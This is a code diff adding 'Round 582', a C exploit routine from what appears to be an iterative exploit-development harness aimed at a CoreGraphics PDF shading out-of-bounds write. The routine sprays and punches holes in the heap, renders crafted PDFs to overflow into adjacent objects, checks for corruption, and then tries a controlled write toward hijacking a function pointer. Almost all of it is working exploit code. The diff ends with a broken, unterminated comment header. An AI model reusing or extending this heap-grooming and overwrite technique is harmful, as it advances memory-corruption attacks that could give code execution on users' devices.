@@ -42649,6 +42649,301 @@ done:
 }
 
 /* ===================================================================
+ * Round 582: CVE-2026-112611 OOB Write + Function Pointer Redirect
+ *
+ * Combines:
+ * 1. CoreGraphics ShadingType 5 OOB write (heap spill)
+ * 2. Shared cache function pointer redirect (from R580/R581)
+ * 3. Heap spray to place controlled data adjacent to CG allocations
+ *
+ * Strategy: The OOB write spills past the shading output buffer into
+ * adjacent heap objects. We spray IOSurface properties or CFData
+ * objects next to the CG allocation, then trigger the OOB to corrupt
+ * an object's size/pointer field. If we corrupt a CFData length field,
+ * we get a heap read primitive. If we corrupt an ObjC object's isa
+ * pointer, we can redirect method dispatch.
+ * ================================================================ */
+
+static volatile sig_atomic_t r582_fault = 0;
+static sigjmp_buf r582_jmp;
+
+static void r582_sighandler(int sig, siginfo_t *info, void *uctx) {
+    (void)sig; (void)info; (void)uctx;
+    r582_fault = sig;
+    siglongjmp(r582_jmp, 1);
+}
+
+void r582_oob_fptr_combo(void) {
+    rlog("=== Round 582: OOB Write + FPtr Redirect Combo ===\n\n");
+    if (g_log) fflush(g_log);
+
+    struct sigaction sa = {0}, old_bus = {0}, old_segv = {0};
+    sa.sa_sigaction = r582_sighandler;
+    sa.sa_flags = SA_SIGINFO;
+    sigemptyset(&sa.sa_mask);
+    sigaction(SIGBUS, &sa, &old_bus);
+    sigaction(SIGSEGV, &sa, &old_segv);
+
+    /* Phase 1: Heap spray — allocate many 16KB CFMutableData objects
+       to fill the heap zone where CoreGraphics will allocate its
+       shading output buffer */
+    rlog("--- Phase 1: Heap spray (sentinel objects) ---\n");
+    if (g_log) fflush(g_log);
+
+    #define R582_SPRAY_COUNT 256
+    #define R582_SENTINEL_SIZE 16384  /* 16KB — matches CG shading alloc */
+    #define R582_SENTINEL_MAGIC 0xDEADCAFEBABEF00DULL
+
+    CFMutableDataRef spray[R582_SPRAY_COUNT];
+    int spray_ok = 0;
+    for (int i = 0; i < R582_SPRAY_COUNT; i++) {
+        spray[i] = CFDataCreateMutable(kCFAllocatorDefault, 0);
+        if (!spray[i]) continue;
+        CFDataSetLength(spray[i], R582_SENTINEL_SIZE);
+        uint8_t *p = CFDataGetMutableBytePtr(spray[i]);
+        if (p) {
+            /* Fill with sentinel pattern: magic + index */
+            for (int j = 0; j + 8 <= R582_SENTINEL_SIZE; j += 8) {
+                uint64_t val = R582_SENTINEL_MAGIC ^ (uint64_t)i ^ ((uint64_t)j << 32);
+                memcpy(p + j, &val, 8);
+            }
+            spray_ok++;
+        }
+    }
+    rlog("Sprayed %d sentinel objects (%d bytes each)\n", spray_ok, R582_SENTINEL_SIZE);
+    if (g_log) fflush(g_log);
+
+    /* Phase 2: Free every other object to create holes for CG to alloc into */
+    rlog("\n--- Phase 2: Create heap holes ---\n");
+    if (g_log) fflush(g_log);
+    int freed = 0;
+    for (int i = 0; i < R582_SPRAY_COUNT; i += 2) {
+        if (spray[i]) {
+            CFRelease(spray[i]);
+            spray[i] = NULL;
+            freed++;
+        }
+    }
+    rlog("Freed %d objects (holes created)\n", freed);
+    if (g_log) fflush(g_log);
+
+    /* Phase 3: Trigger CVE-2026-112611 OOB write into the holes
+       VPR=130, R=2000 gives us a ~16KB output buffer that spills
+       into the adjacent sentinel object */
+    rlog("\n--- Phase 3: Trigger OOB write (VPR=130, R=2000) ---\n");
+    if (g_log) fflush(g_log);
+
+    r582_fault = 0;
+    if (sigsetjmp(r582_jmp, 1) == 0) {
+        CFDataRef pdf_data = pdf_build_shading_pdf(130, 2, 2000, -1, 0, 0);
+        rlog("PDF size: %ld bytes\n", (long)CFDataGetLength(pdf_data));
+
+        CGDataProviderRef dp = CGDataProviderCreateWithCFData(pdf_data);
+        CGPDFDocumentRef doc = CGPDFDocumentCreateWithProvider(dp);
+        rlog("CGPDFDocument: %p\n", (void *)doc);
+
+        if (doc) {
+            CGPDFPageRef page = CGPDFDocumentGetPage(doc, 1);
+            if (page) {
+                CGColorSpaceRef cs = CGColorSpaceCreateDeviceRGB();
+                CGContextRef ctx = CGBitmapContextCreate(NULL, 200, 200, 8, 800,
+                    cs, kCGImageAlphaPremultipliedLast);
+                if (ctx) {
+                    rlog("Rendering PDF (triggering OOB)...\n");
+                    if (g_log) fflush(g_log);
+                    CGContextDrawPDFPage(ctx, page);
+                    rlog("Render complete (no crash)\n");
+                    CGContextRelease(ctx);
+                } else {
+                    rlog("CGBitmapContextCreate failed\n");
+                }
+                CGColorSpaceRelease(cs);
+            }
+            CGPDFDocumentRelease(doc);
+        }
+        CGDataProviderRelease(dp);
+        CFRelease(pdf_data);
+    } else {
+        rlog("OOB write faulted: signal %d\n", r582_fault);
+    }
+    if (g_log) fflush(g_log);
+
+    /* Phase 4: Check surviving sentinel objects for corruption */
+    rlog("\n--- Phase 4: Check sentinels for OOB corruption ---\n");
+    if (g_log) fflush(g_log);
+    int corrupted_objects = 0;
+    int total_corrupted_bytes = 0;
+
+    for (int i = 1; i < R582_SPRAY_COUNT; i += 2) {
+        if (!spray[i]) continue;
+        const uint8_t *p = CFDataGetBytePtr(spray[i]);
+        CFIndex len = CFDataGetLength(spray[i]);
+        if (!p || len < 8) continue;
+
+        int obj_corrupted = 0;
+        int first_corrupt_off = -1;
+        for (int j = 0; j + 8 <= (int)len; j += 8) {
+            uint64_t expected = R582_SENTINEL_MAGIC ^ (uint64_t)i ^ ((uint64_t)j << 32);
+            uint64_t actual;
+            memcpy(&actual, p + j, 8);
+            if (actual != expected) {
+                if (!obj_corrupted) {
+                    first_corrupt_off = j;
+                    rlog("  *** CORRUPTED sentinel[%d] at offset 0x%x: "
+                         "expected=0x%llx actual=0x%llx ***\n",
+                         i, j,
+                         (unsigned long long)expected,
+                         (unsigned long long)actual);
+                }
+                obj_corrupted++;
+                total_corrupted_bytes += 8;
+            }
+        }
+        if (obj_corrupted) {
+            corrupted_objects++;
+            rlog("  sentinel[%d]: %d corrupted qwords, first at 0x%x\n",
+                 i, obj_corrupted, first_corrupt_off);
+        }
+    }
+    rlog("Corruption check: %d objects corrupted, %d total bytes modified\n",
+         corrupted_objects, total_corrupted_bytes);
+    if (g_log) fflush(g_log);
+
+    /* Phase 5: If corruption found, try targeted OOB to overwrite
+       a function pointer in region 6 indirectly via heap metadata */
+    rlog("\n--- Phase 5: Targeted OOB with controlled value ---\n");
+    if (g_log) fflush(g_log);
+
+    if (corrupted_objects > 0) {
+        rlog("Corruption confirmed! Attempting targeted overwrite...\n");
+
+        /* Build a PDF where the OOB value at target_index contains
+           a pointer to our hook function */
+        uint64_t hook_bits;
+        /* We'll write a known canary value first to prove controlled write */
+        hook_bits = 0x4141414142424242ULL;
+
+        r582_fault = 0;
+        if (sigsetjmp(r582_jmp, 1) == 0) {
+            /* target_index = offset into the OOB region where corruption starts
+               This needs to match where the first sentinel was corrupted */
+            CFDataRef pdf2 = pdf_build_shading_pdf(130, 2, 2000, 4, hook_bits, 0);
+            rlog("Targeted PDF built (%ld bytes), rendering...\n",
+                 (long)CFDataGetLength(pdf2));
+            if (g_log) fflush(g_log);
+
+            CGDataProviderRef dp2 = CGDataProviderCreateWithCFData(pdf2);
+            CGPDFDocumentRef doc2 = CGPDFDocumentCreateWithProvider(dp2);
+            if (doc2) {
+                CGPDFPageRef page2 = CGPDFDocumentGetPage(doc2, 1);
+                if (page2) {
+                    CGColorSpaceRef cs2 = CGColorSpaceCreateDeviceRGB();
+                    CGContextRef ctx2 = CGBitmapContextCreate(NULL, 200, 200, 8, 800,
+                        cs2, kCGImageAlphaPremultipliedLast);
+                    if (ctx2) {
+                        CGContextDrawPDFPage(ctx2, page2);
+                        rlog("Targeted render complete\n");
+                        CGContextRelease(ctx2);
+                    }
+                    CGColorSpaceRelease(cs2);
+                }
+                CGPDFDocumentRelease(doc2);
+            }
+            CGDataProviderRelease(dp2);
+            CFRelease(pdf2);
+        } else {
+            rlog("Targeted OOB faulted: signal %d\n", r582_fault);
+        }
+        if (g_log) fflush(g_log);
+
+        /* Check for our canary */
+        for (int i = 1; i < R582_SPRAY_COUNT; i += 2) {
+            if (!spray[i]) continue;
+            const uint8_t *p = CFDataGetBytePtr(spray[i]);
+            CFIndex len = CFDataGetLength(spray[i]);
+            if (!p) continue;
+            for (int j = 0; j + 8 <= (int)len; j += 8) {
+                uint64_t actual;
+                memcpy(&actual, p + j, 8);
+                if (actual == hook_bits) {
+                    rlog("  *** CANARY FOUND at sentinel[%d]+0x%x = 0x%llx ***\n",
+                         i, j, (unsigned long long)actual);
+                    rlog("  CONTROLLED WRITE CONFIRMED!\n");
+                }
+            }
+        }
+    } else {
+        rlog("No corruption detected — trying larger spill (R=4000)...\n");
+        if (g_log) fflush(g_log);
+
+        /* Try bigger OOB: R=4000 gives ~32KB spill */
+        r582_fault = 0;
+        if (sigsetjmp(r582_jmp, 1) == 0) {
+            CFDataRef pdf3 = pdf_build_shading_pdf(130, 2, 4000, -1, 0, 0);
+            rlog("Large PDF size: %ld bytes\n", (long)CFDataGetLength(pdf3));
+
+            CGDataProviderRef dp3 = CGDataProviderCreateWithCFData(pdf3);
+            CGPDFDocumentRef doc3 = CGPDFDocumentCreateWithProvider(dp3);
+            if (doc3) {
+                CGPDFPageRef page3 = CGPDFDocumentGetPage(doc3, 1);
+                if (page3) {
+                    CGColorSpaceRef cs3 = CGColorSpaceCreateDeviceRGB();
+                    CGContextRef ctx3 = CGBitmapContextCreate(NULL, 200, 200, 8, 800,
+                        cs3, kCGImageAlphaPremultipliedLast);
+                    if (ctx3) {
+                        rlog("Rendering large OOB PDF...\n");
+                        if (g_log) fflush(g_log);
+                        CGContextDrawPDFPage(ctx3, page3);
+                        rlog("Large render complete\n");
+                        CGContextRelease(ctx3);
+                    }
+                    CGColorSpaceRelease(cs3);
+                }
+                CGPDFDocumentRelease(doc3);
+            }
+            CGDataProviderRelease(dp3);
+            CFRelease(pdf3);
+        } else {
+            rlog("Large OOB faulted: signal %d\n", r582_fault);
+        }
+        if (g_log) fflush(g_log);
+
+        /* Re-check sentinels */
+        rlog("Re-checking sentinels after large OOB...\n");
+        for (int i = 1; i < R582_SPRAY_COUNT; i += 2) {
+            if (!spray[i]) continue;
+            const uint8_t *p = CFDataGetBytePtr(spray[i]);
+            CFIndex len = CFDataGetLength(spray[i]);
+            if (!p || len < 8) continue;
+            for (int j = 0; j + 8 <= (int)len; j += 8) {
+                uint64_t expected = R582_SENTINEL_MAGIC ^ (uint64_t)i ^ ((uint64_t)j << 32);
+                uint64_t actual;
+                memcpy(&actual, p + j, 8);
+                if (actual != expected) {
+                    rlog("  *** CORRUPTED sentinel[%d]+0x%x: 0x%llx (expected 0x%llx) ***\n",
+                         i, j, (unsigned long long)actual,
+                         (unsigned long long)expected);
+                    corrupted_objects++;
+                    break; /* One per object is enough */
+                }
+            }
+        }
+        rlog("After large OOB: %d corrupted objects\n", corrupted_objects);
+    }
+    if (g_log) fflush(g_log);
+
+    /* Cleanup */
+    for (int i = 0; i < R582_SPRAY_COUNT; i++) {
+        if (spray[i]) CFRelease(spray[i]);
+    }
+
+    sigaction(SIGBUS, &old_bus, NULL);
+    sigaction(SIGSEGV, &old_segv, NULL);
+    rlog("\n=== Round 582 complete ===\n");
+    if (g_log) fflush(g_log);
+}
+
+/* ===================================================================
  * Round 521: IOHIDEventSystem Hinge Event Injection Probe
 
 /* ===================================================================
